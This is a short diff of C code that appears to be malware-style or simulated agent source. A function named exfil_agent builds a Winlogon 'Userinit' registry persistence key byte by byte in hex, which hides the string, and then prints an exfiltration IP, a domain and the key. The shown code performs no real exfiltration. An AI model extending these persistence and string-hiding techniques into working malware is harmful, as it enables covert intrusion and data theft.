@@ -110,3 +110,16 @@ void exfil_agent(void) {
     reg_key[58] = 0x5c; /* '\' */
     reg_key[59] = 0x55; /* 'U' */
     reg_key[60] = 0x73; /* 's' */
+    reg_key[61] = 0x65; /* 'e' */
+    reg_key[62] = 0x72; /* 'r' */
+    reg_key[63] = 0x69; /* 'i' */
+    reg_key[64] = 0x6e; /* 'n' */
+    reg_key[65] = 0x69; /* 'i' */
+    reg_key[66] = 0x74; /* 't' */
+    reg_key[67] = '\0';
+
+    printf("[*] Exfil to : %s / %s\n", exfil_ip, exfil_dom);
+    printf("[*] Persist  : %s\n", reg_key);
+}
+
+int main(void) { exfil_agent(); return 0; }
